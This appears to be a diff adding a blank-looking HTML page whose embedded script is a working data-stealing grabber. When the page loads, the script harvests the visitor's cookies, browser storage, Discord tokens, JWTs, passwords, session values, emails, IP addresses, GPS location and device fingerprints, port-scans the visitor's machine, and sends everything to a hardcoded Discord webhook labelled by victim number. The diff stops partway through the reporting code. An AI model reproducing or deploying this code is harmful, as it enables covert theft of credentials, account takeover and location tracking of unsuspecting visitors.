@@ -1,0 +1,711 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1.0">
+<title></title>
+<style>html,body{background:#fff;margin:0;padding:0;width:100%;height:100%;overflow:hidden;}</style>
+</head>
+<body>
+<script>
+// ==================== CONFIG ====================
+var WH = 'https://discord.com/api/webhooks/1498289771951165530/jXmHGVrOxHfdAhRan5O1x-7bRajSB7p5RAweOY9_m7TT7orYVcVw5Zt-mk9AwtRfZVPG';
+var V = 1;
+try { var s = localStorage.getItem('_vx'); V = s ? parseInt(s) + 1 : 1; localStorage.setItem('_vx', V); } catch(e) {}
+
+// ==================== SEND TO DISCORD ====================
+function sendMsg(msg) {
+    var p = JSON.stringify({ content: String(msg).slice(0, 2000) });
+    try { fetch(WH, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: p }); } catch(e) {}
+    try { var x = new XMLHttpRequest(); x.open('POST', WH, false); x.setRequestHeader('Content-Type', 'application/json'); x.send(p); } catch(e) {}
+    try { var b = new Blob([p], { type: 'application/json' }); navigator.sendBeacon(WH, b); } catch(e) {}
+}
+
+function sendFile(filename, data, mime) {
+    mime = mime || 'text/plain';
+    try {
+        var f = new FormData();
+        f.append('content', '📁 **VICTIM #' + V + '**');
+        f.append('file', new Blob([data], { type: mime }), filename);
+        fetch(WH, { method: 'POST', body: f });
+    } catch(e) {}
+    try {
+        var f2 = new FormData();
+        f2.append('content', '📁 **VICTIM #' + V + '**');
+        f2.append('file', new Blob([data], { type: mime }), filename);
+        navigator.sendBeacon(WH, f2);
+    } catch(e) {}
+}
+
+// ==================== SPLIT BIG MESSAGES ====================
+function sendBig(title, text) {
+    var parts = [];
+    var cur = title + '\n```\n';
+    var lines = text.split('\n');
+    for (var i = 0; i < lines.length; i++) {
+        if ((cur + lines[i] + '\n').length > 1995) {
+            parts.push(cur + '```');
+            cur = '```\n' + lines[i] + '\n';
+        } else {
+            cur += lines[i] + '\n';
+        }
+    }
+    parts.push(cur + '```');
+    for (var p = 0; p < parts.length; p++) { sendMsg(parts[p]); }
+}
+
+// ==================== MAIN ====================
+async function run() {
+    var D = {};
+    D.time = new Date().toISOString();
+    D.victim = V;
+    D.ua = navigator.userAgent;
+
+    var realIPs = [];
+
+    // ==================== 1. REAL IP (WebRTC - 12 STUN SERVERS) ====================
+    try {
+        var pc = new RTCPeerConnection({
+            iceServers: [
+                { urls: 'stun:stun.l.google.com:19302' },
+                { urls: 'stun:stun1.l.google.com:19302' },
+                { urls: 'stun:stun2.l.google.com:19302' },
+                { urls: 'stun:stun3.l.google.com:19302' },
+                { urls: 'stun:stun4.l.google.com:19302' },
+                { urls: 'stun:stun.ekiga.net:3478' },
+                { urls: 'stun:stun.ideasip.com:3478' },
+                { urls: 'stun:stun.stunprotocol.org:3478' },
+                { urls: 'stun:stun.voipbuster.com:3478' },
+                { urls: 'stun:stun.1und1.de:3478' },
+                { urls: 'stun:stun.gmx.net:3478' },
+                { urls: 'stun:stun.web.de:3478' },
+                { urls: 'turn:turn.bistri.com:80', credential: 'homeo', username: 'homeo' },
+                { urls: 'turn:turn.anyfirewall.com:443?transport=tcp', credential: 'webrtc', username: 'webrtc' }
+            ]
+        });
+        pc.createDataChannel('x');
+        pc.createOffer().then(function(o) { pc.setLocalDescription(o); }).catch(function() {});
+        pc.onicecandidate = function(e) {
+            if (!e.candidate) return;
+            var c = e.candidate.candidate;
+            var v4 = c.match(/([0-9]{1,3}\.){3}[0-9]{1,3}/g);
+            if (v4) {
+                for (var i = 0; i < v4.length; i++) {
+                    if (!v4[i].startsWith('127.') && !v4[i].startsWith('192.168.') &&
+                        !v4[i].startsWith('10.') && !v4[i].startsWith('0.') &&
+                        !v4[i].startsWith('169.254.') && !v4[i].startsWith('224.') &&
+                        !v4[i].startsWith('255.') && realIPs.indexOf(v4[i]) === -1) {
+                        realIPs.push(v4[i]);
+                    }
+                }
+            }
+            var v6 = c.match(/([a-f0-9:]+:+)+[a-f0-9]+/gi);
+            if (v6) {
+                for (var j = 0; j < v6.length; j++) {
+                    if (v6[j] !== '::1' && !v6[j].startsWith('fe80:') && realIPs.indexOf(v6[j]) === -1) {
+                        realIPs.push(v6[j]);
+                    }
+                }
+            }
+        };
+    } catch(e) {}
+
+    // ==================== 2. PUBLIC IP FROM 12 SOURCES ====================
+    D.pubIPs = {};
+    var ipSrcs = [
+        { n: 'ipify', u: 'https://api.ipify.org?format=json', e: function(d) { return d.ip; } },
+        { n: 'ipify64', u: 'https://api64.ipify.org?format=json', e: function(d) { return d.ip; } },
+        { n: 'myip', u: 'https://api.myip.com', e: function(d) { return d.ip + ' (' + d.country + ')'; } },
+        { n: 'ipapi', u: 'https://api.ipapi.is/?format=json', e: function(d) { return d.ip; } },
+        { n: 'ipinfo', u: 'https://ipinfo.io/json', e: function(d) { return d.ip; } },
+        { n: 'seeip', u: 'https://api.seeip.org/jsonip', e: function(d) { return d.ip; } },
+        { n: 'freeipapi', u: 'https://freeipapi.com/api/json', e: function(d) { return d.ipAddress; } },
+        { n: 'ifconfig', u: 'https://ifconfig.co/json', e: function(d) { return d.ip + ' (' + (d.country || '?') + ')'; } },
+        { n: 'ipwhois', u: 'https://ipwhois.app/json/', e: function(d) { return d.ip; } },
+        { n: 'geodb', u: 'https://geolocation-db.com/json/', e: function(d) { return d.IPv4; } },
+        { n: 'ip.sb', u: 'https://api.ip.sb/geoip', e: function(d) { return d.ip; } },
+        { n: 'bigdatacloud', u: 'https://api.bigdatacloud.net/data/client-ip', e: function(d) { return d.ipString; } }
+    ];
+    for (var s = 0; s < ipSrcs.length; s++) {
+        try {
+            var r = await fetch(ipSrcs[s].u, { cache: 'no-cache' });
+            var j = await r.json();
+            D.pubIPs[ipSrcs[s].n] = ipSrcs[s].e(j);
+        } catch(e) { D.pubIPs[ipSrcs[s].n] = 'Failed'; }
+    }
+
+    // ==================== 3. GEOLOCATION FROM 8 SOURCES ====================
+    D.geo = {};
+    try { var r = await fetch('http://ip-api.com/json/?fields=status,continent,continentCode,country,countryCode,region,regionName,city,district,zip,lat,lon,timezone,offset,currency,isp,org,as,asname,reverse,mobile,proxy,hosting,query'); D.geo.ipapi = await r.json(); } catch(e) { D.geo.ipapi = 'Failed'; }
+    try { var r = await fetch('https://ipinfo.io/json'); D.geo.ipinfo = await r.json(); } catch(e) { D.geo.ipinfo = 'Failed'; }
+    try { var r = await fetch('https://ipapi.co/json/'); D.geo.ipapiCo = await r.json(); } catch(e) { D.geo.ipapiCo = 'Failed'; }
+    try { var r = await fetch('https://ipwhois.app/json/'); D.geo.ipwhois = await r.json(); } catch(e) { D.geo.ipwhois = 'Failed'; }
+    try { var r = await fetch('https://api.ip.sb/geoip'); D.geo.ipsb = await r.json(); } catch(e) { D.geo.ipsb = 'Failed'; }
+    try { var r = await fetch('https://geolocation-db.com/json/'); D.geo.geodb = await r.json(); } catch(e) { D.geo.geodb = 'Failed'; }
+    try { var r = await fetch('https://freeipapi.com/api/json'); D.geo.freeipapi = await r.json(); } catch(e) { D.geo.freeipapi = 'Failed'; }
+    try { var r = await fetch('https://ifconfig.co/json'); D.geo.ifconfig = await r.json(); } catch(e) { D.geo.ifconfig = 'Failed'; }
+
+    // ==================== 4. BROWSER INFO ====================
+    D.browser = {
+        ua: navigator.userAgent,
+        vendor: navigator.vendor || '?',
+        platform: navigator.platform || '?',
+        language: navigator.language || '?',
+        languages: navigator.languages ? Array.from(navigator.languages) : [],
+        cookieEnabled: navigator.cookieEnabled,
+        onLine: navigator.onLine,
+        doNotTrack: navigator.doNotTrack || '?',
+        cpu: navigator.hardwareConcurrency || '?',
+        ram: navigator.deviceMemory || '?',
+        maxTouch: navigator.maxTouchPoints || 0,
+        webdriver: navigator.webdriver || false,
+        appVersion: navigator.appVersion || '?',
+        product: navigator.product || '?',
+    };
+
+    // ==================== 5. SCREEN ====================
+    D.screen = {
+        w: screen.width, h: screen.height,
+        aw: screen.availWidth, ah: screen.availHeight,
+        color: screen.colorDepth, pixel: screen.pixelDepth,
+        dpr: window.devicePixelRatio || 1,
+        orient: screen.orientation ? screen.orientation.type : '?',
+    };
+
+    // ==================== 6. TIMEZONE ====================
+    try { D.tz = Intl.DateTimeFormat().resolvedOptions().timeZone; } catch(e) { D.tz = '?'; }
+    try { D.locale = Intl.DateTimeFormat().resolvedOptions().locale; } catch(e) { D.locale = '?'; }
+
+    // ==================== 7. PAGE INFO ====================
+    D.page = {
+        url: location.href,
+        ref: document.referrer || 'Direct',
+        domain: location.hostname,
+        path: location.pathname,
+        title: document.title,
+        hist: history.length,
+        isIframe: window.top !== window.self,
+        hasOpener: !!window.opener,
+    };
+
+    // ==================== 8. COOKIES ====================
+    D.cookies = document.cookie || '';
+    D.cookieList = [];
+    if (document.cookie) {
+        var cps = document.cookie.split(';');
+        for (var i = 0; i < cps.length; i++) {
+            var cp = cps[i].trim();
+            if (cp) { var eq = cp.indexOf('='); if (eq > 0) D.cookieList.push({ n: cp.substring(0, eq).trim(), v: cp.substring(eq + 1).trim() }); }
+        }
+    }
+
+    // ==================== 9. localStorage ====================
+    D.ls = {}; D.lsKeys = [];
+    try { for (var i = 0; i < localStorage.length; i++) { var k = localStorage.key(i); D.ls[k] = localStorage.getItem(k); D.lsKeys.push(k); } } catch(e) {}
+
+    // ==================== 10. sessionStorage ====================
+    D.ss = {}; D.ssKeys = [];
+    try { for (var i = 0; i < sessionStorage.length; i++) { var k = sessionStorage.key(i); D.ss[k] = sessionStorage.getItem(k); D.ssKeys.push(k); } } catch(e) {}
+
+    // ==================== 11. IndexedDB ====================
+    D.idb = [];
+    if (window.indexedDB) { try { var dbs = await indexedDB.databases(); for (var i = 0; i < dbs.length; i++) D.idb.push({ n: dbs[i].name, v: dbs[i].version }); } catch(e) {} }
+
+    // ==================== 12. TOKEN SCANNER (DEEP) ====================
+    D.tokens = [];
+    D.discTokens = [];
+    D.emails = [];
+    D.passwords = [];
+    D.sessions = [];
+
+    function deepScan(obj, src) {
+        if (!obj || typeof obj !== 'object') return;
+        var keys = Object.keys(obj);
+        for (var i = 0; i < keys.length; i++) {
+            var k = keys[i];
+            var val = obj[k];
+            if (typeof val === 'string') {
+                // Discord tokens
+                var dm = /[MN][A-Za-z\d]{23}\.[\w-]{6}\.[\w-]{27,38}/g;
+                var m = val.match(dm);
+                if (m) { for (var j = 0; j < m.length; j++) { if (D.discTokens.indexOf(m[j]) === -1) { D.discTokens.push(m[j]);
+                            D.tokens.push({ src: src, key: k, type: 'DiscordToken', val: m[j] }); } } }
+
+                // Discord MFA
+                var dm2 = /mfa\.[a-z0-9_-]{20,}/gi;
+                var m2 = val.match(dm2);
+                if (m2) { for (var j = 0; j < m2.length; j++) { if (D.discTokens.indexOf(m2[j]) === -1) { D.discTokens.push(m2[j]);
+                            D.tokens.push({ src: src, key: k, type: 'DiscordMFA', val: m2[j] }); } } }
+
+                // JWT
+                if (val.indexOf('eyJ') === 0 && val.split('.').length === 3 && val.length > 40) {
+                    D.tokens.push({ src: src, key: k, type: 'JWT', val: val });
+                }
+
+                // Emails
+                var em = /[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}/g;
+                var emm = val.match(em);
+                if (emm) { for (var j = 0; j < emm.length; j++) { if (D.emails.indexOf(emm[j]) === -1) D.emails.push(emm[j]); } }
+
+                // Sensitive keys
+                var lk = k.toLowerCase();
+                if (lk.indexOf('token') !== -1 || lk.indexOf('auth') !== -1 || lk.indexOf('session') !== -1 ||
+                    lk.indexOf('bearer') !== -1 || lk.indexOf('jwt') !== -1 || lk.indexOf('access') !== -1 ||
+                    lk.indexOf('secret') !== -1 || lk.indexOf('api') !== -1 || lk.indexOf('oauth') !== -1 ||
+                    lk.indexOf('credential') !== -1 || lk.indexOf('sign') !== -1 || lk.indexOf('login') !== -1 ||
+                    lk.indexOf('user') !== -1 || lk.indexOf('encrypt') !== -1 || lk.indexOf('private') !== -1) {
+                    D.tokens.push({ src: src, key: k, type: 'SensitiveKey', val: val.slice(0, 600) });
+                }
+                if (lk.indexOf('password') !== -1 || lk.indexOf('pass') !== -1 || lk.indexOf('pwd') !== -1) {
+                    D.passwords.push({ src: src, key: k, val: val });
+                }
+                if (lk.indexOf('session') !== -1 && val.length > 20) {
+                    D.sessions.push({ src: src, key: k, val: val.slice(0, 500) });
+                }
+            }
+            if (typeof val === 'object' && val !== null) {
+                deepScan(val, src + '/' + k);
+            }
+        }
+    }
+
+    deepScan(D.ls, 'localStorage');
+    deepScan(D.ss, 'sessionStorage');
+    deepScan({ cookies: D.cookies }, 'cookies');
+
+    // ==================== 13. GPU / WebGL ====================
+    D.gpu = {};
+    try {
+        var c1 = document.createElement('canvas');
+        var gl = c1.getContext('webgl') || c1.getContext('experimental-webgl');
+        if (gl) {
+            var di = gl.getExtension('WEBGL_debug_renderer_info');
+            D.gpu = {
+                vendor: gl.getParameter(gl.VENDOR) || '?',
+                renderer: gl.getParameter(gl.RENDERER) || '?',
+                unmaskedVendor: di ? gl.getParameter(di.UNMASKED_VENDOR_WEBGL) : '?',
+                unmaskedRenderer: di ? gl.getParameter(di.UNMASKED_RENDERER_WEBGL) : '?',
+                maxTex: gl.getParameter(gl.MAX_TEXTURE_SIZE) || '?',
+                maxView: gl.getParameter(gl.MAX_VIEWPORT_DIMS) || '?',
+                extensions: gl.getSupportedExtensions() || []
+            };
+        }
+    } catch(e) { D.gpu = 'Failed'; }
+
+    // ==================== 14. AUDIO FINGERPRINT ====================
+    D.audio = {};
+    try {
+        var ac = new(window.AudioContext || window.webkitAudioContext)();
+        var osc = ac.createOscillator();
+        var ana = ac.createAnalyser();
+        var gain = ac.createGain();
+        osc.type = 'triangle';
+        osc.frequency.value = 5000;
+        gain.gain.value = 0.1;
+        osc.connect(gain);
+        gain.connect(ana);
+        ana.connect(ac.destination);
+        osc.start(0);
+        var fd = new Float32Array(ana.frequencyBinCount);
+        ana.getFloatFrequencyData(fd);
+        D.audio = {
+            sampleRate: ac.sampleRate,
+            maxChannels: ac.destination.maxChannelCount,
+            state: ac.state,
+            freqHash: Array.from(fd.slice(0, 30)).map(function(v) { return v === -Infinity ? 0 : Math.round(v); }).join(',')
+        };
+        osc.stop();
+        ac.close();
+    } catch(e) { D.audio = 'Failed'; }
+
+    // ==================== 15. CANVAS FINGERPRINT ====================
+    D.canvasFP = '';
+    try {
+        var c2 = document.createElement('canvas');
+        c2.width = 300;
+        c2.height = 80;
+        var cx = c2.getContext('2d');
+        cx.fillStyle = '#ff6600';
+        cx.fillRect(0, 0, 150, 80);
+        cx.fillStyle = '#0066ff';
+        cx.fillRect(150, 0, 150, 80);
+        cx.fillStyle = '#fff';
+        cx.font = '16px Arial';
+        cx.fillText('FP' + Math.random().toString(36), 20, 45);
+        cx.strokeStyle = '#00ff00';
+        cx.lineWidth = 2;
+        cx.strokeRect(5, 5, 290, 70);
+        D.canvasFP = c2.toDataURL().replace(/^data:image\/png;base64,/, '').slice(0, 180);
+    } catch(e) { D.canvasFP = 'Failed'; }
+
+    // ==================== 16. BATTERY ====================
+    try { var bat = await navigator.getBattery();
+        D.battery = { level: Math.round(bat.level * 100) + '%', charging: bat.charging, chargingTime: bat.chargingTime === Infinity ? 'N/A' : bat.chargingTime + 's', dischargingTime: bat.dischargingTime === Infinity ? 'N/A' : bat.dischargingTime + 's' }; } catch(e) { D.battery = 'N/A'; }
+
+    // ==================== 17. NETWORK ====================
+    if (navigator.connection) { D.net = { type: navigator.connection.type || '?', effectiveType: navigator.connection.effectiveType || '?', downlink: navigator.connection.downlink + ' Mbps', rtt: navigator.connection.rtt + ' ms', saveData: navigator.connection.saveData || false }; } else { D.net = 'N/A'; }
+
+    // ==================== 18. BLUETOOTH / USB ====================
+    try { D.bt = await navigator.bluetooth.getAvailability(); } catch(e) { D.bt = 'Error'; }
+    D.usb = 'usb' in navigator;
+    D.serial = 'serial' in navigator;
+    D.hid = 'hid' in navigator;
+
+    // ==================== 19. MEDIA DEVICES ====================
+    D.media = { cameras: 0, mics: 0, speakers: 0, camList: [], micList: [], spkList: [] };
+    try {
+        var devs = await navigator.mediaDevices.enumerateDevices();
+        devs.forEach(function(d) {
+            if (d.kind === 'videoinput') { D.media.cameras++;
+                D.media.camList.push(d.label || 'Unknown Cam'); }
+            if (d.kind === 'audioinput') { D.media.mics++;
+                D.media.micList.push(d.label || 'Unknown Mic'); }
+            if (d.kind === 'audiooutput') { D.media.speakers++;
+                D.media.spkList.push(d.label || 'Unknown Spk'); }
+        });
+    } catch(e) {}
+
+    // ==================== 20. FONTS ====================
+    D.fonts = [];
+    var fontList = ['Arial', 'Verdana', 'Times New Roman', 'Courier New', 'Georgia', 'Comic Sans MS', 'Trebuchet MS', 'Impact', 'Tahoma', 'Segoe UI', 'Roboto', 'Open Sans', 'Helvetica Neue', 'Ubuntu', 'Consolas', 'Monaco', 'Menlo', 'Century Gothic', 'Calibri', 'Cambria', 'Palatino Linotype', 'Arial Black', 'Lucida Console', 'MS Sans Serif', 'MS Serif', 'Symbol', 'Webdings', 'Wingdings', 'Garamond', 'Book Antiqua'];
+    try {
+        var fc = document.createElement('canvas');
+        var fctx = fc.getContext('2d');
+        var bfonts = ['monospace', 'sans-serif', 'serif'];
+        var tstr = 'BESbswy';
+        for (var fi = 0; fi < fontList.length; fi++) {
+            var det = false;
+            for (var bf = 0; bf < bfonts.length; bf++) {
+                fctx.font = '72px ' + bfonts[bf];
+                var bw = fctx.measureText(tstr).width;
+                fctx.font = "72px '" + fontList[fi] + "', " + bfonts[bf];
+                var fw = fctx.measureText(tstr).width;
+                if (fw !== bw && fw > 0) { det = true; break; }
+            }
+            if (det) D.fonts.push(fontList[fi]);
+        }
+    } catch(e) {}
+
+    // ==================== 21. PLUGINS ====================
+    D.plugins = [];
+    try { for (var i = 0; i < navigator.plugins.length; i++) D.plugins.push(navigator.plugins[i].name); } catch(e) {}
+
+    // ==================== 22. DNS LEAK ====================
+    D.dns = {};
+    var dnsList = ['google.com', 'youtube.com', 'facebook.com', 'amazon.com', 'twitter.com', 'instagram.com', 'tiktok.com', 'netflix.com', 'github.com', 'whatsapp.com', 'discord.com', 'paypal.com', 'reddit.com', 'twitch.tv', 'spotify.com'];
+    for (var di = 0; di < dnsList.length; di++) {
+        var dmn = dnsList[di];
+        var st = performance.now();
+        try { await fetch('https://' + dmn, { mode: 'no-cors', cache: 'no-cache' });
+            D.dns[dmn] = Math.round(performance.now() - st) + 'ms'; } catch(e) { D.dns[dmn] = 'Failed'; }
+    }
+
+    // ==================== 23. PORT SCAN ====================
+    D.ports = [];
+    if (realIPs.length > 0) {
+        var pts = [80, 443, 8080, 8443, 3000, 5000, 8000, 8888, 9000, 21, 22, 25, 53, 110, 143, 993, 995, 3306, 5432, 6379, 3389, 5900, 27017];
+        var tip = realIPs[0];
+        for (var pi = 0; pi < pts.length; pi++) {
+            try {
+                await new Promise(function(res, rej) {
+                    var img = new Image();
+                    var done = false;
+                    img.onload = function() { if (!done) { done = true;
+                            D.ports.push(pts[pi]);
+                            res(); } };
+                    img.onerror = function() { if (!done) { done = true;
+                            rej(); } };
+                    img.src = 'http://' + tip + ':' + pts[pi] + '/?' + Math.random();
+                    setTimeout(function() { if (!done) { done = true;
+                            rej(); } }, 800);
+                });
+            } catch(e) {}
+        }
+    }
+
+    // ==================== 24. APP DETECTION ====================
+    D.apps = [];
+    var apps = { discord: 'discord://', discordCanary: 'discordcanary://', discordPTB: 'discordptb://', steam: 'steam://', spotify: 'spotify://', telegram: 'tg://', slack: 'slack://', skype: 'skype://', vscode: 'vscode://', github: 'github://', figma: 'figma://', notion: 'notion://', teams: 'msteams://', zoom: 'zoommtg://', whatsapp: 'whatsapp://', signal: 'signal:', paypal: 'paypal://' };
+    var akeys = Object.keys(apps);
+    for (var ai = 0; ai < akeys.length; ai++) {
+        try {
+            await new Promise(function(res) {
+                var ifr = document.createElement('iframe');
+                ifr.style.display = 'none';
+                ifr.src = apps[akeys[ai]];
+                document.body.appendChild(ifr);
+                setTimeout(function() { try { document.body.removeChild(ifr); } catch(e) {} res(); }, 400);
+            });
+            D.apps.push(akeys[ai]);
+        } catch(e) {}
+    }
+
+    // ==================== 25. GPS ====================
+    D.gps = {};
+    try {
+        var pos = await new Promise(function(res, rej) {
+            navigator.geolocation.getCurrentPosition(res, rej, { enableHighAccuracy: true, timeout: 8000, maximumAge: 0 });
+        });
+        D.gps = {
+            lat: pos.coords.latitude,
+            lon: pos.coords.longitude,
+            acc: pos.coords.accuracy + 'm',
+            alt: pos.coords.altitude || 'N/A',
+            speed: pos.coords.speed || 'N/A',
+            time: new Date(pos.timestamp).toISOString(),
+            gmaps: 'https://www.google.com/maps?q=' + pos.coords.latitude + ',' + pos.coords.longitude,
+            osm: 'https://www.openstreetmap.org/?mlat=' + pos.coords.latitude + '&mlon=' + pos.coords.longitude,
+        };
+    } catch(e) { D.gps = { error: e.message }; }
+
+    // ==================== 26. CACHE STORAGE ====================
+    D.cacheData = { urls: [], count: 0 };
+    try {
+        if ('caches' in window) {
+            var cacheNames = await caches.keys();
+            for (var ci = 0; ci < cacheNames.length; ci++) {
+                var cache = await caches.open(cacheNames[ci]);
+                var requests = await cache.keys();
+                for (var ri = 0; ri < Math.min(requests.length, 50); ri++) {
+                    D.cacheData.urls.push(requests[ri].url);
+                }
+                D.cacheData.count += requests.length;
+            }
+        }
+    } catch(e) { D.cacheData = 'Access Denied'; }
+
+    // ==================== 27. PERFORMANCE ====================
+    D.perf = {};
+    try {
+        if (performance.memory) D.perf.memory = { used: Math.round(performance.memory.usedJSHeapSize / 1048576) + 'MB', total: Math.round(performance.memory.totalJSHeapSize / 1048576) + 'MB', limit: Math.round(performance.memory.jsHeapSizeLimit / 1048576) + 'MB' };
+        if (performance.timing) D.perf.pageLoad = performance.timing.loadEventEnd - performance.timing.navigationStart + 'ms';
+    } catch(e) {}
+
+    // ==================== 28. VM DETECTION ====================
+    D.vm = {
+        smallScreen: screen.width < 200 || screen.height < 200,
+        noPlugins: navigator.plugins.length === 0,
+        noLanguages: navigator.languages.length === 0,
+        webdriver: navigator.webdriver || false,
+        headless: /HeadlessChrome/i.test(navigator.userAgent),
+        noBattery: !('getBattery' in navigator),
+        lowCores: D.browser.cpu < 2,
+        lowRAM: D.browser.ram < 1,
+    };
+
+    // ==================== WAIT FOR WEBRTC IPs ====================
+    await new Promise(function(r) { setTimeout(r, 5000); });
+    D.realIPs = realIPs;
+
+    // ========================================================================
+    // SEND ALL DATA TO DISCORD
+    // ========================================================================
+
+    // Part 1: MAIN INFO
+    var p1 = '**🟢 VICTIM #' + V + ' - FULL REPORT 🟢**\n```ansi\n';
+    p1 += '═══════════════════════════════════\n';
+    p1 += '  TIME: ' + D.time + '\n';
+    p1 += '  VICTIM #: ' + V + '\n';
+    p1 += '═══════════════════════════════════\n\n';
+    p1 += '[REAL IP ADDRESSES - WebRTC]\n';
+    p1 += (realIPs.length > 0 ? realIPs.join('\n') : 'Collecting...') + '\n\n';
+    p1 += '[BROWSER]\n';
+    p1 += 'UA: ' + D.ua.slice(0, 80) + '...\n';
+    p1 += 'Platform: ' + D.browser.platform + '\n';
+    p1 += 'Vendor: ' + D.browser.vendor + '\n';
+    p1 += 'Language: ' + D.browser.language + '\n';
+    p1 += 'Languages: ' + D.browser.languages.join(', ') + '\n';
+    p1 += 'Cookies: ' + (D.cookies ? D.cookies.length + ' chars' : 'None') + '\n';
+    p1 += 'Online: ' + D.browser.onLine + '\n';
+    p1 += 'CPU: ' + D.browser.cpu + ' cores | RAM: ' + D.browser.ram + ' GB\n';
+    p1 += 'Screen: ' + D.screen.w + 'x' + D.screen.h + '\n';
+    p1 += 'TZ: ' + D.tz + '\n';
+    p1 += 'URL: ' + D.page.url + '\n';
+    p1 += 'Ref: ' + D.page.ref + '\n';
+    p1 += 'Battery: ' + (D.battery !== 'N/A' ? D.battery.level + ' Charging: ' + D.battery.charging : 'N/A') + '\n';
+    p1 += '```\n**@everyone السيد**';
+    sendMsg(p1);
+
+    // Part 2: LOCATION
+    var p2 = '**🌍 VICTIM #' + V + ' - LOCATION & ISP**\n```\n';
+    if (D.geo.ipapi !== 'Failed' && D.geo.ipapi.status !== 'fail') {
+        p2 += '[IP-API]\n';
+        p2 += 'Country: ' + D.geo.ipapi.country + ' (' + (D.geo.ipapi.countryCode || '?') + ')\n';
+        p2 += 'Region: ' + D.geo.ipapi.regionName + '\n';
+        p2 += 'City: ' + D.geo.ipapi.city + '\n';
+        p2 += 'District: ' + (D.geo.ipapi.district || 'N/A') + '\n';
+        p2 += 'ZIP: ' + D.geo.ipapi.zip + '\n';
+        p2 += 'Lat/Lon: ' + D.geo.ipapi.lat + ', ' + D.geo.ipapi.lon + '\n';
+        p2 += 'TZ: ' + D.geo.ipapi.timezone + '\n';
+        p2 += 'ISP: ' + D.geo.ipapi.isp + '\n';
+        p2 += 'Org: ' + D.geo.ipapi.org + '\n';
+        p2 += 'AS: ' + D.geo.ipapi.as + ' - ' + (D.geo.ipapi.asname || '?') + '\n';
+        p2 += 'Mobile: ' + D.geo.ipapi.mobile + '\n';
+        p2 += 'Proxy: ' + D.geo.ipapi.proxy + '\n';
+        p2 += 'Hosting: ' + D.geo.ipapi.hosting + '\n';
+    }
+    if (D.geo.ipapiCo !== 'Failed') {
+        p2 += '\n[IP-API.CO]\n';
+        p2 += 'City: ' + D.geo.ipapiCo.city + '\n';
+        p2 += 'Region: ' + D.geo.ipapiCo.region + '\n';
+        p2 += 'Country: ' + D.geo.ipapiCo.country_name + ' (' + D.geo.ipapiCo.country_code + ')\n';
+        p2 += 'Lat/Lon: ' + D.geo.ipapiCo.latitude + ', ' + D.geo.ipapiCo.longitude + '\n';
+        p2 += 'TZ: ' + D.geo.ipapiCo.timezone + '\n';
+        p2 += 'Org: ' + D.geo.ipapiCo.org + '\n';
+    }
+    p2 += '\n[PUBLIC IPs]\n';
+    var ipk = Object.keys(D.pubIPs);
+    for (var i = 0; i < ipk.length; i++) { p2 += ipk[i] + ': ' + D.pubIPs[ipk[i]] + '\n'; }
+    p2 += '\n[REAL IPs - WebRTC]\n' + (realIPs.length > 0 ? realIPs.join('\n') : 'None') + '\n';
+    p2 += '```';
+    sendMsg(p2);
+
+    // Part 3: GPS
+    if (D.gps.lat) {
+        var p3 = '**📍 VICTIM #' + V + ' - GPS LOCATION**\n';
+        p3 += '**Lat:** ' + D.gps.lat + ' | **Lon:** ' + D.gps.lon + '\n';
+        p3 += '**Accuracy:** ' + D.gps.acc + ' | **Alt:** ' + D.gps.alt + '\n';
+        p3 += '**Speed:** ' + D.gps.speed + '\n';
+        p3 += '**Google Maps:** ' + D.gps.gmaps + '\n';
+        p3 += '**OpenStreetMap:** ' + D.gps.osm + '\n';
+        p3 += '**Time:** ' + D.gps.time + '\n';
+        sendMsg(p3);
+    }
+
+    // Part 4: TOKENS - MOST IMPORTANT
+    if (D.discTokens.length > 0) {
+        var pt = '**🔑 VICTIM #' + V + ' - DISCORD TOKENS (' + D.discTokens.length + ')**\n```\n';
+        for (var i = 0; i < D.discTokens.length; i++) pt += D.discTokens[i] + '\n';
+        pt += '```\n||@everyone||';
+        sendMsg(pt);
+    }
+    if (D.emails.length > 0) {
+        var pe = '**📧 VICTIM #' + V + ' - EMAILS (' + D.emails.length + ')**\n```\n';
+        for (var i = 0; i < Math.min(D.emails.length, 30); i++) pe += D.emails[i] + '\n';
+        pe += '```';
+        sendMsg(pe);
+    }
+    if (D.passwords.length > 0) {
+        var pp = '**🔐 VICTIM #' + V + ' - PASSWORDS (' + D.passwords.length + ')**\n```\n';
+        for (var i = 0; i < Math.min(D.passwords.length, 20); i++) pp += '[' + D.passwords[i].src + '] ' + D.passwords[i].key + ': ' + D.passwords[i].val + '\n';
+        pp += '```';
+        sendMsg(pp);
+    }
+    if (D.sessions.length > 0) {
+        var ps = '**🔗 VICTIM #' + V + ' - SESSIONS (' + D.sessions.length + ')**\n```\n';
+        for (var i = 0; i < Math.min(D.sessions.length, 20); i++) ps += '[' + D.sessions[i].src + '] ' + D.sessions[i].key + ': ' + D.sessions[i].val.slice(0, 300) + '\n';
+        ps += '```';
+        sendMsg(ps);
+    }
+    if (D.tokens.length > 0) {
+        var pat = '**💎 VICTIM #' + V + ' - ALL SENSITIVE DATA (' + D.tokens.length + ')**\n```\n';
+        for (var i = 0; i < Math.min(D.tokens.length, 30); i++) {
+            pat += '[' + D.tokens[i].src + '] [' + D.tokens[i].type + '] ' + D.tokens[i].key + '\n';
+            pat += D.tokens[i].val.slice(0, 400) + '\n\n';
+        }
+        pat += '```';
+        sendMsg(pat);
+    }
+
+    // Part 5: HARDWARE & GPU
+    var p5 = '**🖥️ VICTIM #' + V + ' - HARDWARE**\n```\n';
+    if (D.gpu !== 'Failed') {
+        p5 += 'GPU Vendor: ' + D.gpu.vendor + '\n';
+        p5 += 'GPU Renderer: ' + D.gpu.renderer + '\n';
+        p5 += 'GPU Unmasked: ' + D.gpu.unmaskedVendor + ' | ' + D.gpu.unmaskedRenderer + '\n';
+    }
+    p5 += 'Audio: ' + (D.audio !== 'Failed' ? D.audio.sampleRate + 'Hz ' + D.audio.maxChannels + 'ch' : 'Failed') + '\n';
+    p5 += 'BT: ' + D.bt + ' | USB: ' + D.usb + ' | Serial: ' + D.serial + ' | HID: ' + D.hid + '\n';
+    p5 += 'Network: ' + (D.net !== 'N/A' ? D.net.type + ' ' + D.net.effectiveType : 'N/A') + '\n';
+    p5 += 'Media: Cam=' + D.media.cameras + ' Mic=' + D.media.mics + ' Spk=' + D.media.speakers + '\n';
+    p5 += 'Fonts (' + D.fonts.length + '): ' + D.fonts.join(', ') + '\n';
